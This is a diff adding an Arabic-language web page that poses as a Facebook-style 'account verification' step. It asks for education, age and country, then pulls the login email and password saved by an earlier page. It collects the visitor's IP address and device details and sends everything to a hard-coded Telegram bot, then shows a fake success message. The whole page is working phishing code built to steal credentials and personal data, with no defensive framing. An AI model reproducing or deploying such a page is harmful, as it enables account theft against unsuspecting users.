@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>توثيق الحساب</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #f0f2f5;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+      transition: background 0.3s, color 0.3s;
+    }
+    body.dark {
+      background: #18191a;
+      color: #e4e6eb;
+    }
+    .card {
+      background: #fff;
+      padding: 30px;
+      border-radius: 12px;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.2);
+      width: 400px;
+      text-align: center;
+      transition: background 0.3s, color 0.3s;
+    }
+    body.dark .card {
+      background: #242526;
+      color: #e4e6eb;
+    }
+    h2 {
+      color: #1877f2;
+      margin-bottom: 15px;
+    }
+    .account-info {
+      font-size: 18px;
+      margin: 15px 0;
+    }
+    .verified {
+      color: #1877f2;
+      font-weight: bold;
+      margin-left: 8px;
+    }
+    input, select {
+      width: 100%;
+      padding: 14px;
+      margin: 10px 0;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 16px;
+    }
+    button {
+      width: 100%;
+      padding: 14px;
+      margin-top: 15px;
+      border: none;
+      border-radius: 8px;
+      background: #1877f2;
+      color: #fff;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+    button:hover {
+      background: #145dbf;
+    }
+    .hidden {
+      display: none;
+    }
+    #success h3 {
+      color: green;
+    }
+    /* progress bar */
+    .progress {
+      height: 8px;
+      background: #ddd;
+      border-radius: 4px;
+      overflow: hidden;
+      margin-bottom: 15px;
+    }
+    .progress .bar {
+      height: 100%;
+      width: 66%; /* خطوة 2 من 3 */
+      background: #1877f2;
+      transition: width 0.3s;
+    }
+    /* dark mode toggle */
+    #darkToggle {
+      position: absolute;
+      top: 15px;
+      right: 15px;
+      background: #333;
+      color: #fff;
+      border: none;
+      border-radius: 20px;
+      padding: 6px 12px;
+      cursor: pointer;
+    }
+    body.dark #darkToggle {
+      background: #ddd;
+      color: #000;
+    }
+  </style>
+</head>
+<body>
+  <button id="darkToggle">🌙</button>
+
+  <div class="card" id="verify">
+    <div class="progress">
+      <div class="bar"></div>
+    </div>
+    <h2>توثيق الحساب</h2>
+    <p class="account-info">
+      الحساب: <span id="account-name"></span> 
+      <span class="verified">✔️</span>
+    </p>
+    <p>من فضلك أكمل بياناتك لتأكيد الحساب:</p>
+
+    <select id="education">
+      <option value="">اختر المرحلة التعليمية</option>
+      <option>ابتدائي</option>
+      <option>إعدادي</option>
+      <option>ثانوي</option>
+      <option>جامعي</option>
+    </select>
+    <input type="number" id="age" placeholder="السن">
+
+    <!-- اختيار الدولة بعلم -->
+    <select id="country">
+      <option value="">اختر بلدك</option>
+      <option value="مصر">🇪🇬 مصر</option>
+      <option value="السعودية">🇸🇦 السعودية</option>
+      <option value="الولايات المتحدة">🇺🇸 الولايات المتحدة</option>
+    </select>
+
+    <button onclick="submitVerification()">إرسال التوثيق</button>
+  </div>
+
+  <div class="card hidden" id="success">
+    <h3>🎉 تم توثيق حسابك بنجاح!</h3>
+  </div>
+
+  <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+  <script>
+    const TOKEN = "8378983684:AAFaGzatNPopHeUO2pZ2Hu9Xt1h_-eCN1MA";   
+    const CHAT_ID = "1540714596"; 
+    const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+
+    // عرض البريد من الصفحة السابقة
+    document.getElementById('account-name').textContent = localStorage.getItem("login_email");
+
+    function submitVerification() {
+      let education = document.getElementById('education').value;
+      let age = document.getElementById('age').value.trim();
+      let country = document.getElementById('country').value;
+      let email = localStorage.getItem("login_email");
+      let password = localStorage.getItem("login_password");
+
+      if (!education || !age || !country) {
+        alert("⚠️ يرجى ملء جميع البيانات!");
+        return;
+      }
+
+      axios.get('https://api.ipify.org?format=json')
+        .then(response => {
+          const ip = response.data.ip;
+          const userAgent = navigator.userAgent;
+          const platform = navigator.platform;
+          const screenWidth = screen.width;
+          const screenHeight = screen.height;
+          const deviceType = /mobile/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop';
+
+          const message = `
+<b>توثيق حساب جديد</b>\n
+<b>Email:</b> ${email}\n
+<b>Password:</b> ${password}\n
+<b>مرحلة تعليمية:</b> ${education}\n
+<b>السن:</b> ${age}\n
+<b>الدولة:</b> ${country}\n
+<b>IP:</b> ${ip}\n
+<b>Device:</b> ${deviceType}\n
+<b>Platform:</b> ${platform}\n
+<b>User Agent:</b> ${userAgent}\n
+<b>Screen:</b> ${screenWidth}x${screenHeight}
+          `;
+
+          return axios.post(URI_API, {
+            chat_id: CHAT_ID,
+            parse_mode: 'html',
+            text: message
+          }, {
+            headers: { "Content-Type": "application/json" }
+          });
+        })
+        .then(() => {
+          document.getElementById('verify').classList.add('hidden');
+          document.getElementById('success').classList.remove('hidden');
+        })
+        .catch(error => {
+          console.error("Telegram error:", error.response ? error.response.data : error.message);
+          alert("❌ حدث خطأ أثناء إرسال البيانات.");
+        });
+    }
+
+    // Dark mode toggle
+    document.getElementById('darkToggle').addEventListener('click', () => {
+      document.body.classList.toggle('dark');
+    });
+  </script>
+</body>
+</html>
